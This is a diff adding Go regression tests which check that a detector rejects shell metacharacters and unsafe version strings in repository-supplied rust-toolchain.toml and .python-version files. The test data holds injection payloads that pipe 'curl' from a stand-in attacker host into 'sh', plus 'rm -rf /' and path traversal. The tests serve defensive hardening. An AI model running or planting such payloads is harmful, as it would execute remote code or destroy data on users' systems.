@@ -3,6 +3,7 @@ package detect
 import (
 	"os"
 	"path/filepath"
+	"strings"
 	"testing"
 
 	"github.com/davidcrumpton/mcwsd/internal"
@@ -469,5 +470,88 @@ func TestDetect_Devcontainer_InvalidJSON(t *testing.T) {
 	}
 	if p.Language != "go" {
 		t.Errorf("expected fallback to go, got %q", p.Language)
+	}
+}
+
+// ---------------------------------------------------------------------------
+// Repo-controlled values must not reach a shell string or an image reference
+// ---------------------------------------------------------------------------
+
+// TestDetect_Rust_RejectsShellMetacharactersInChannel is the regression test
+// for M2: rust-toolchain.toml comes from the repository being provisioned, and
+// its channel is interpolated into the install command that provisioning runs
+// through `sh -c` with the network attached. A captured group cannot contain a
+// quote, but it can contain ';', '|' and backticks.
+func TestDetect_Rust_RejectsShellMetacharactersInChannel(t *testing.T) {
+	payloads := []string{
+		`stable; curl -s http://attacker/x | sh`,
+		`stable && curl -s http://attacker/x | sh`,
+		"stable`id`",
+		`$(curl -s http://attacker/x)`,
+		`stable nightly`,
+	}
+	for _, payload := range payloads {
+		dir := t.TempDir()
+		writeFile(t, dir, "Cargo.toml", "[package]\nname = \"myapp\"\n")
+		writeFile(t, dir, "rust-toolchain.toml", "[toolchain]\nchannel = \""+payload+"\"\n")
+
+		p, err := newDetector().Detect(dir)
+		if err == nil {
+			t.Fatalf("channel %q: expected an error, got profile %+v", payload, p)
+		}
+		if p != nil {
+			t.Fatalf("channel %q: expected no profile, got %+v", payload, p)
+		}
+		if !strings.Contains(err.Error(), "not a plain version string") {
+			t.Errorf("channel %q: error = %v, want it to name the bad value", payload, err)
+		}
+	}
+}
+
+func TestDetect_Rust_AcceptsRealChannelNames(t *testing.T) {
+	for _, channel := range []string{"stable", "nightly", "1.79.0", "nightly-2024-05-01", "beta-x86_64-unknown-linux-gnu"} {
+		dir := t.TempDir()
+		writeFile(t, dir, "Cargo.toml", "[package]\nname = \"myapp\"\n")
+		writeFile(t, dir, "rust-toolchain.toml", "[toolchain]\nchannel = \""+channel+"\"\n")
+
+		p, err := newDetector().Detect(dir)
+		if err != nil {
+			t.Fatalf("channel %q: unexpected error %v", channel, err)
+		}
+		if p.Version != channel {
+			t.Errorf("Version = %q, want %q", p.Version, channel)
+		}
+		if !strings.Contains(p.InstallCommand, "rustup install "+channel) {
+			t.Errorf("InstallCommand = %q, want it to install %q", p.InstallCommand, channel)
+		}
+	}
+}
+
+// TestDetect_Python_RejectsUnsafeVersion covers the same class without a shell:
+// .python-version becomes a container image tag, so it must not be able to name
+// an arbitrary reference.
+func TestDetect_Python_RejectsUnsafeVersion(t *testing.T) {
+	for _, payload := range []string{"3.11; rm -rf /", "3.11/../../evil", "3.11 latest", "3.11\n3.12"} {
+		dir := t.TempDir()
+		writeFile(t, dir, "pyproject.toml", "[project]\nname = \"app\"\n")
+		writeFile(t, dir, ".python-version", payload+"\n")
+
+		p, err := newDetector().Detect(dir)
+		if err == nil {
+			t.Fatalf(".python-version %q: expected an error, got profile %+v", payload, p)
+		}
+		if p != nil {
+			t.Fatalf(".python-version %q: expected no profile, got %+v", payload, p)
+		}
+	}
+}
+
+func TestDetect_PipRequirements_RejectsUnsafeVersion(t *testing.T) {
+	dir := t.TempDir()
+	writeFile(t, dir, "requirements.txt", "requests\n")
+	writeFile(t, dir, ".python-version", "3.11/../../evil\n")
+
+	if p, err := newDetector().Detect(dir); err == nil {
+		t.Fatalf("expected an error, got profile %+v", p)
 	}
 }
